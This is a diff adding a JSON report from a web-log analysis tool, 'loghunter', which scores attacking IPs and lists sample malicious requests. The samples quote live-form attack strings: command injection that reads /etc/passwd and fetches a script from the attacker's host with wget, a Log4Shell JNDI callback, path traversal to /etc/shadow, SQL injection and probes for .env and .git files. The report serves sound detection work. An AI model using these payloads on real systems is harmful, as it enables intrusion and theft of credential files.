@@ -1,0 +1,294 @@
+{
+  "tool": "loghunter",
+  "version": "1.0.0",
+  "generated_at": "2026-12-09T16:27:27+08:00",
+  "window": {
+    "first": "2026-12-08T08:01:12+08:00",
+    "last": "2026-12-09T16:05:57+08:00"
+  },
+  "summary": {
+    "lines": 63,
+    "suspicious_requests": 58,
+    "categories": {
+      "Scanner": 23,
+      "SQLi": 8,
+      "XSS": 2,
+      "PathTraversal": 6,
+      "SSRF": 1,
+      "CommandInjection": 3,
+      "Log4j": 1,
+      "Upload": 3,
+      "SensitiveFile": 6,
+      "Recon": 5
+    },
+    "status_codes": {
+      "200": 31,
+      "201": 1,
+      "302": 2,
+      "400": 1,
+      "403": 1,
+      "404": 22,
+      "500": 5
+    }
+  },
+  "top_ips": [
+    {
+      "ip": "203.0.113.99",
+      "score": 112.5,
+      "level": "critical",
+      "hits": 9,
+      "categories": [
+        "CommandInjection",
+        "Log4j",
+        "PathTraversal",
+        "Upload"
+      ],
+      "worst": "critical",
+      "notfound": 0
+    },
+    {
+      "ip": "203.0.113.45",
+      "score": 86.5,
+      "level": "high",
+      "hits": 15,
+      "categories": [
+        "SQLi",
+        "Scanner"
+      ],
+      "worst": "high",
+      "notfound": 2
+    },
+    {
+      "ip": "192.0.2.77",
+      "score": 61.0,
+      "level": "high",
+      "hits": 6,
+      "categories": [
+        "PathTraversal",
+        "SSRF",
+        "XSS"
+      ],
+      "worst": "high",
+      "notfound": 0
+    },
+    {
+      "ip": "45.155.205.233",
+      "score": 57.5,
+      "level": "medium",
+      "hits": 20,
+      "categories": [
+        "Recon",
+        "Scanner",
+        "SensitiveFile"
+      ],
+      "worst": "high",
+      "notfound": 12
+    },
+    {
+      "ip": "198.51.100.23",
+      "score": 50.5,
+      "level": "medium",
+      "hits": 4,
+      "categories": [
+        "SQLi",
+        "XSS"
+      ],
+      "worst": "high",
+      "notfound": 0
+    },
+    {
+      "ip": "192.0.2.14",
+      "score": 28.0,
+      "level": "medium",
+      "hits": 4,
+      "categories": [
+        "Recon",
+        "SensitiveFile"
+      ],
+      "worst": "high",
+      "notfound": 8
+    }
+  ],
+  "samples": [
+    {
+      "ip": "203.0.113.99",
+      "time": "08/Dec/2026:11:20:45 +0800",
+      "time_short": "08/Dec 11:20:45",
+      "method": "GET",
+      "path": "/api/ping?host=127.0.0.1%3Bcat+%2Fetc%2Fpasswd",
+      "status": 500,
+      "category": "CommandInjection",
+      "severity": "critical",
+      "rule": "命令注入",
+      "status_label": "Error"
+    },
+    {
+      "ip": "203.0.113.99",
+      "time": "08/Dec/2026:11:21:02 +0800",
+      "time_short": "08/Dec 11:21:02",
+      "method": "GET",
+      "path": "/?x=${jndi:ldap://203.0.113.99:1389/a}",
+      "status": 400,
+      "category": "Log4j",
+      "severity": "critical",
+      "rule": "Log4Shell JNDI 注入",
+      "status_label": "BadReq"
+    },
+    {
+      "ip": "203.0.113.99",
+      "time": "08/Dec/2026:11:21:30 +0800",
+      "time_short": "08/Dec 11:21:30",
+      "method": "GET",
+      "path": "/api/ping?host=127.0.0.1%7Cwhoami",
+      "status": 500,
+      "category": "CommandInjection",
+      "severity": "critical",
+      "rule": "命令注入",
+      "status_label": "Error"
+    },
+    {
+      "ip": "203.0.113.99",
+      "time": "09/Dec/2026:11:12:40 +0800",
+      "time_short": "09/Dec 11:12:40",
+      "method": "GET",
+      "path": "/api/ping?host=127.0.0.1;wget+http://203.0.113.99/x.sh",
+      "status": 500,
+      "category": "CommandInjection",
+      "severity": "critical",
+      "rule": "命令注入",
+      "status_label": "Error"
+    },
+    {
+      "ip": "192.0.2.14",
+      "time": "09/Dec/2026:14:30:02 +0800",
+      "time_short": "09/Dec 14:30:02",
+      "method": "GET",
+      "path": "/.env.bak",
+      "status": 404,
+      "category": "SensitiveFile",
+      "severity": "high",
+      "rule": "敏感文件探测",
+      "status_label": "NotFound"
+    },
+    {
+      "ip": "192.0.2.14",
+      "time": "09/Dec/2026:14:30:03 +0800",
+      "time_short": "09/Dec 14:30:03",
+      "method": "GET",
+      "path": "/.git/HEAD",
+      "status": 404,
+      "category": "SensitiveFile",
+      "severity": "high",
+      "rule": "敏感文件探测",
+      "status_label": "NotFound"
+    },
+    {
+      "ip": "192.0.2.14",
+      "time": "09/Dec/2026:14:30:08 +0800",
+      "time_short": "09/Dec 14:30:08",
+      "method": "GET",
+      "path": "/.svn/entries",
+      "status": 404,
+      "category": "SensitiveFile",
+      "severity": "high",
+      "rule": "敏感文件探测",
+      "status_label": "NotFound"
+    },
+    {
+      "ip": "192.0.2.77",
+      "time": "08/Dec/2026:10:41:50 +0800",
+      "time_short": "08/Dec 10:41:50",
+      "method": "GET",
+      "path": "/download?file=../../../../etc/passwd",
+      "status": 200,
+      "category": "PathTraversal",
+      "severity": "high",
+      "rule": "目录穿越",
+      "status_label": "OK"
+    },
+    {
+      "ip": "192.0.2.77",
+      "time": "08/Dec/2026:10:42:03 +0800",
+      "time_short": "08/Dec 10:42:03",
+      "method": "GET",
+      "path": "/download?file=..%2f..%2f..%2fetc%2fshadow",
+      "status": 403,
+      "category": "PathTraversal",
+      "severity": "high",
+      "rule": "目录穿越",
+      "status_label": "Forbidden"
+    },
+    {
+      "ip": "198.51.100.23",
+      "time": "08/Dec/2026:10:04:11 +0800",
+      "time_short": "08/Dec 10:04:11",
+      "method": "GET",
+      "path": "/login?user=admin%27+OR+%271%27%3D%271",
+      "status": 302,
+      "category": "SQLi",
+      "severity": "high",
+      "rule": "布尔条件注入",
+      "status_label": "Found"
+    },
+    {
+      "ip": "198.51.100.23",
+      "time": "09/Dec/2026:09:51:40 +0800",
+      "time_short": "09/Dec 09:51:40",
+      "method": "GET",
+      "path": "/index.php?id=1%27+AND+%271%27%3D%271",
+      "status": 200,
+      "category": "SQLi",
+      "severity": "high",
+      "rule": "布尔条件注入",
+      "status_label": "OK"
+    },
+    {
+      "ip": "198.51.100.23",
+      "time": "09/Dec/2026:09:52:11 +0800",
+      "time_short": "09/Dec 09:52:11",
+      "method": "GET",
+      "path": "/index.php?id=1+extractvalue%281%2Cconcat%28%29%29",
+      "status": 500,
+      "category": "SQLi",
+      "severity": "high",
+      "rule": "读库/报错注入",
+      "status_label": "Error"
+    },
+    {
+      "ip": "203.0.113.45",
+      "time": "08/Dec/2026:09:12:03 +0800",
+      "time_short": "08/Dec 09:12:03",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "category": "Scanner",
+      "severity": "high",
+      "rule": "已知扫描器 UA",
+      "status_label": "OK"
+    },
+    {
+      "ip": "203.0.113.45",
+      "time": "08/Dec/2026:09:12:04 +0800",
+      "time_short": "08/Dec 09:12:04",
+      "method": "GET",
+      "path": "/index.php?id=1",
+      "status": 200,
+      "category": "Scanner",
+      "severity": "high",
+      "rule": "已知扫描器 UA",
+      "status_label": "OK"
+    },
+    {
+      "ip": "203.0.113.45",
+      "time": "08/Dec/2026:09:12:05 +0800",
+      "time_short": "08/Dec 09:12:05",
+      "method": "GET",
+      "path": "/index.php?id=1%27",
+      "status": 500,
+      "category": "Scanner",
+      "severity": "high",
+      "rule": "已知扫描器 UA",
+      "status_label": "Error"
+    }
+  ]
+}
